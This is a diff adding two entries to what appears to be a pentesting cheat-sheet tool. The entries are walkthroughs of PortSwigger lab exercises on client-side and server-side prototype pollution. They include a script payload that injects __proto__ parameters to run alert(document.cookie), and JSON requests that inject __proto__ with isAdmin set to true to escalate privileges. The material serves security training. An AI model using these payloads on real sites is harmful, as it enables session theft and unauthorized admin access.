@@ -946,6 +946,125 @@ After several iterations, one of the Intruder responses will contain a victims s
 ##### END EXPLOITATION
 `
             },
+            {
+                title: "'Client-side prototype pollution' attack",
+                explanation: "Use 'Client-side prototype pollution' to achieve DOM-based XSS",
+                language: "language-markdown",
+                command: "Client-side prototype-pollution",
+                command_variation: `##### REQUIREMENTS:
+- Burp Suite with the **Autovader** extension installed
+- BURP active scanner message : Client-side prototype pollution
+
+##### REFERENCE:
+https://portswigger.net/web-security/prototype-pollution/client-side/lab-prototype-pollution-client-side-prototype-pollution-in-third-party-libraries
+https://portswigger.net/web-security/prototype-pollution/client-side
+https://youtu.be/-tBWrKOzMDs
+
+##### DESCRIPTION:
+This walkthrough demonstrates exploiting a client-side prototype pollution vulnerability in a web application. The vulnerability allows an attacker to manipulate the prototype of JavaScript objects, which can lead to various security issues, including DOM-based XSS.
+
+##### START EXPLOITATION
+
+# 1. Use **Autovader** (Burp extension) to scan for prototype pollution.
+   > Right-click the request in Burp > Extensions > Autovader > *Prototype Pollution*
+
+# 2. If prototype pollution is found, open Burp's built-in Chromium browser.
+# 3. Open the **DOM Invader** extension (pre-installed).
+# 4. Under **Attack Types**, enable prototype pollution testing.
+# 5. Navigate to the target URL and start the prototype pollution scan.
+# 6. After scanning, DOM Invader may offer an auto-exploit option if it finds anything.
+# 7. At last, build the payload you want to deliver to the victim:
+
+<script>
+window.location = "https://0a5c00ab04f8a3f5831ad3d300c60089.web-security-academy.net/#__proto__[d0992d86]=lnfwrihon&__proto__[hitCallback]=alert(document.cookie)"
+</script>
+
+##### END EXPLOITATION`
+            },
+            {
+                title: "'Server-side prototype pollution' attack",
+                explanation: "Use 'Server-side prototype pollution' to achieve DOM-based XSS",
+                language: "language-markdown",
+                command: "Server-side prototype-pollution",
+                command_variation: `##### REQUIREMENTS:
+- BURP active scanner message: N/A:, check for POST/PUT requests with a JSON body
+
+##### REFERENCE:
+https://portswigger.net/web-security/prototype-pollution/server-side/lab-privilege-escalation-via-server-side-prototype-pollution
+https://portswigger.net/web-security/prototype-pollution/server-side
+https://www.youtube.com/watch?v=vS4ud1ENc9w
+
+##### DESCRIPTION
+This walkthrough demonstrates Server-side prototype pollution via a JSON request. Injecting a __proto__ key with isAdmin: true pollutes Object.prototype, escalating privileges to admin and allowing deletion of the user carlos.
+
+##### START EXPLOITATION
+
+# 1. Log in with the credentials \`wiener:peter\`.
+   > Use the provided account to authenticate before testing.
+
+# 2. Locate a **POST** or **PUT** request that submits a JSON object (e.g. the update-address form).
+# 3. Send the request through Burp and note the normal **happy-flow** request/response:
+
+REQUEST:
+\`\`\`
+{
+  "address_line_1": "Wiener HQ",
+  "address_line_2": "One Wiener Way",
+  "city": "Wienerville",
+  "postcode": "BU1 1RP",
+  "country": "UK",
+  "sessionId": "wmYnpptRVyX3fPBo3EB3gwOkBVgmmSFF"
+}
+\`\`\`
+RESPONSE:
+\`\`\`
+{
+  "username": "wiener",
+  "firstname": "Peter",
+  "lastname": "Wiener",
+  "address_line_1": "Wiener HQ",
+  "address_line_2": "One Wiener Way",
+  "city": "Wienerville",
+  "postcode": "BU1 1RP",
+  "country": "UK",
+  "isAdmin": false
+}
+\`\`\`
+# 4. Observe the gadget property \`"isAdmin": false\` in the response body.
+# 5. Inject a \`__proto__\` key into the request to pollute \`Object.prototype\` and set \`isAdmin\` to true:
+
+REQUEST 2:
+\`\`\`
+{
+  "address_line_1": "Wiener HQ",
+  "address_line_2": "One Wiener Way",
+  "city": "Wienerville",
+  "postcode": "BU1 1RP",
+  "country": "UK",
+  "sessionId": "wmYnpptRVyX3fPBo3EB3gwOkBVgmmSFF",
+  "__proto__": {
+    "isAdmin": true
+  }
+}
+\`\`\`
+RESPONSE 2:
+\`\`\`
+{
+  "username": "wiener",
+  "firstname": "Peter",
+  "lastname": "Wiener",
+  "address_line_1": "Wiener HQ",
+  "address_line_2": "One Wiener Way",
+  "city": "Wienerville",
+  "postcode": "BU1 1RP",
+  "country": "UK",
+  "isAdmin": true
+}
+\`\`\`
+# 6. Confirm the response now returns \`"isAdmin": true\` - privileges escalated.
+
+##### END EXPLOITATION`
+            },
 
             // {
             //     title: "'<...>' attack",
